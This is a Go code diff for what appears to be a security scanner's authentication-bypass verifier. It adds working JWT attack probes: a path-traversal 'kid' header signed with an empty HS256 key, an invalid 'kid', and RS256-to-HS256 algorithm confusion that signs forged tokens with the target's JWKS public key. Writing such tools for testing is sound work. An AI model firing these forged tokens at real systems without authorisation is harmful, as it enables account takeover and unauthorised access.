@@ -4,13 +4,21 @@ import (
 	"bytes"
 	"cmp"
 	"context"
+	"crypto/hmac"
+	"crypto/rsa"
+	"crypto/sha256"
+	"crypto/x509"
 	"encoding/base64"
 	"encoding/json"
+	"encoding/pem"
 	"fmt"
+	"math/big"
+	"net/http"
 	"net/url"
 	"regexp"
 	"slices"
 	"strings"
+	"time"
 
 	"github.com/Autumn-27/artex/db"
 	"github.com/Autumn-27/artex/traffic"
@@ -191,6 +199,175 @@ func forgeAlgNoneJWT(loc jwtLocation, algValue string) (string, bool) {
 		return "", false
 	}
 	return base64.RawURLEncoding.EncodeToString(encoded) + "." + loc.payloadB64 + ".", true
+}
+
+func hasAdvancedJWTProbeHint(f *db.DBFinding) (wantExp, wantKid, wantConfusion bool) {
+	if f == nil {
+		return false, false, false
+	}
+	s := strings.ToLower(f.VulnClass + " " + f.Name + " " + f.Summary)
+	wantExp = oracleContainsAny(s, "expired", "exp claim", "expiration")
+	wantKid = advancedAuthVectorWords.MatchString(s) && regexp.MustCompile(`(?i)\bkid\b`).MatchString(s)
+	wantConfusion = oracleContainsAny(s, "key confusion", "algorithm confusion", "alg confusion", "rs256", "hs256", "jwks")
+	return wantExp, wantKid, wantConfusion
+}
+
+func isJWTExpiredAt(payloadB64 string, now time.Time) bool {
+	payloadJSON, ok := decodeBase64URL(payloadB64)
+	if !ok {
+		return false
+	}
+	var claims map[string]any
+	if json.Unmarshal(payloadJSON, &claims) != nil || claims == nil {
+		return false
+	}
+	rawExp, ok := claims["exp"]
+	if !ok || rawExp == nil {
+		return false
+	}
+	var expUnix int64
+	switch v := rawExp.(type) {
+	case float64:
+		expUnix = int64(v)
+	case json.Number:
+		expUnix, _ = v.Int64()
+	default:
+		return false
+	}
+	return expUnix > 0 && expUnix < now.UTC().Unix()-30
+}
+
+func signHS256JWT(headerMap map[string]any, payloadB64 string, secret []byte) (string, bool) {
+	hdrBytes, err := json.Marshal(headerMap)
+	if err != nil {
+		return "", false
+	}
+	hdrB64 := base64.RawURLEncoding.EncodeToString(hdrBytes)
+	signingInput := hdrB64 + "." + payloadB64
+	mac := hmac.New(sha256.New, secret)
+	_, _ = mac.Write([]byte(signingInput))
+	sigB64 := base64.RawURLEncoding.EncodeToString(mac.Sum(nil))
+	return signingInput + "." + sigB64, true
+}
+
+func forgeInvalidKidJWTs(loc jwtLocation) []struct {
+	label string
+	token string
+} {
+	headerJSON, ok := decodeBase64URL(loc.headerB64)
+	if !ok {
+		return nil
+	}
+	var baseHdr map[string]any
+	if json.Unmarshal(headerJSON, &baseHdr) != nil || baseHdr == nil {
+		return nil
+	}
+	var out []struct {
+		label string
+		token string
+	}
+	// Probe 1: /dev/null path-traversal kid signed with empty HS256 key.
+	hdr1 := make(map[string]any, len(baseHdr)+2)
+	for k, v := range baseHdr {
+		hdr1[k] = v
+	}
+	hdr1["alg"] = "HS256"
+	hdr1["kid"] = "../../../../dev/null"
+	if tok, ok := signHS256JWT(hdr1, loc.payloadB64, nil); ok {
+		out = append(out, struct{ label, token string }{"kid path traversal (/dev/null)", tok})
+	}
+	// Probe 2: nonexistent kid with original signature.
+	hdr2 := make(map[string]any, len(baseHdr)+1)
+	for k, v := range baseHdr {
+		hdr2[k] = v
+	}
+	hdr2["kid"] = "artex-invalid-kid-99999"
+	if hb, err := json.Marshal(hdr2); err == nil {
+		tok := base64.RawURLEncoding.EncodeToString(hb) + "." + loc.payloadB64 + "." + loc.sigB64
+		out = append(out, struct{ label, token string }{"invalid kid header", tok})
+	}
+	return out
+}
+
+func rsaPublicKeyPEMsFromJWKS(body []byte) [][]byte {
+	var doc struct {
+		Keys []struct {
+			Kty string `json:"kty"`
+			N   string `json:"n"`
+			E   string `json:"e"`
+		} `json:"keys"`
+	}
+	if json.Unmarshal(body, &doc) != nil {
+		return nil
+	}
+	var pems [][]byte
+	for _, k := range doc.Keys {
+		if !strings.EqualFold(k.Kty, "RSA") || k.N == "" || k.E == "" {
+			continue
+		}
+		nb, okN := decodeBase64URL(k.N)
+		eb, okE := decodeBase64URL(k.E)
+		if !okN || !okE || len(nb) == 0 || len(eb) == 0 {
+			continue
+		}
+		eVal := int(new(big.Int).SetBytes(eb).Int64())
+		if eVal <= 0 {
+			continue
+		}
+		pub := &rsa.PublicKey{N: new(big.Int).SetBytes(nb), E: eVal}
+		if der, err := x509.MarshalPKIXPublicKey(pub); err == nil {
+			pems = append(pems, pem.EncodeToMemory(&pem.Block{Type: "PUBLIC KEY", Bytes: der}))
+		}
+		if der1 := x509.MarshalPKCS1PublicKey(pub); len(der1) > 0 {
+			pems = append(pems, pem.EncodeToMemory(&pem.Block{Type: "RSA PUBLIC KEY", Bytes: der1}))
+		}
+		if len(pems) >= 4 {
+			break
+		}
+	}
+	return pems
+}
+
+func (s *Server) forgeJWKSAlgConfusionJWTs(ctx context.Context, baseURL string, loc jwtLocation) []string {
+	if !strings.HasPrefix(loc.alg, "rs") && !strings.HasPrefix(loc.alg, "ps") {
+		return nil
+	}
+	u, err := url.Parse(baseURL)
+	if err != nil || u.Scheme == "" || u.Host == "" {
+		return nil
+	}
+	jwksURL := u.Scheme + "://" + u.Host + "/.well-known/jwks.json"
+	if err := s.validateOracleURL(ctx, jwksURL); err != nil {
+		return nil
+	}
+	res, err := s.oracleSend(ctx, traffic.ReplayRequest{
+		Method: http.MethodGet,
+		URL:    jwksURL,
+	})
+	if err != nil || res.Status < 200 || res.Status >= 300 || len(res.Body) == 0 {
+		return nil
+	}
+	headerJSON, ok := decodeBase64URL(loc.headerB64)
+	if !ok {
+		return nil
+	}
+	var baseHdr map[string]any
+	if json.Unmarshal(headerJSON, &baseHdr) != nil || baseHdr == nil {
+		return nil
+	}
+	pems := rsaPublicKeyPEMsFromJWKS(res.Body)
+	var out []string
+	for _, pubPEM := range pems {
+		hdr := make(map[string]any, len(baseHdr)+1)
+		for k, v := range baseHdr {
+			hdr[k] = v
+		}
+		hdr["alg"] = "HS256"
+		if tok, ok := signHS256JWT(hdr, loc.payloadB64, pubPEM); ok {
+			out = append(out, tok)
+		}
+	}
+	return out
 }
 
 func isAuthRejectedResponse(res traffic.ReplayResult) bool {
@@ -383,6 +560,44 @@ func (s *Server) runAuthBypassOracle(ctx context.Context, f *db.DBFinding, bindi
 				}
 			} else {
 				allJWTRejected = false
+			}
+		}
+
+		// Advanced JWT validators (jwt_advanced): expired exp, invalid/traversal kid,
+		// and RS256->HS256 algorithm confusion using the target's JWKS public key.
+		// Only executed when finding metadata targets those vectors so standard
+		// auth bypass control counts and non-bypass safety invariants stay intact.
+		wantExp, wantKid, wantConfusion := hasAdvancedJWTProbeHint(f)
+		if wantExp && strongProof && isJWTExpiredAt(jwtLoc.payloadB64, time.Now().UTC()) {
+			return oRes("jwt_advanced", OracleProven, 3, controls,
+				fmt.Sprintf("JWT expired token bypass verified: token with past exp claim returned HTTP %d (unauth HTTP %d)", baseRes.Status, unauthRes.Status))
+		}
+		if wantKid {
+			for _, probe := range forgeInvalidKidJWTs(jwtLoc) {
+				reqKid := baseReq
+				reqKid.Headers = replaceJWTInHeaders(baseReq.Headers, jwtLoc, probe.token)
+				resKid, sendErr := s.oracleSend(noRefreshCtx, reqKid)
+				if sendErr == nil {
+					controls++
+					if strongProof && authProbeMatchesBaseline(resKid, normBase) {
+						return oRes("jwt_advanced", OracleProven, 3, controls,
+							fmt.Sprintf("JWT %s bypass verified: tampered token returned identical HTTP %d payload (unauth HTTP %d)", probe.label, resKid.Status, unauthRes.Status))
+					}
+				}
+			}
+		}
+		if wantConfusion {
+			for _, tok := range s.forgeJWKSAlgConfusionJWTs(noRefreshCtx, baseReq.URL, jwtLoc) {
+				reqConf := baseReq
+				reqConf.Headers = replaceJWTInHeaders(baseReq.Headers, jwtLoc, tok)
+				resConf, sendErr := s.oracleSend(noRefreshCtx, reqConf)
+				if sendErr == nil {
+					controls++
+					if strongProof && authProbeMatchesBaseline(resConf, normBase) {
+						return oRes("jwt_advanced", OracleProven, 3, controls,
+							fmt.Sprintf("JWT RS256-to-HS256 algorithm confusion verified via JWKS public key: forged HS256 token returned identical HTTP %d payload (unauth HTTP %d)", resConf.Status, unauthRes.Status))
+					}
+				}
 			}
 		}
 	}
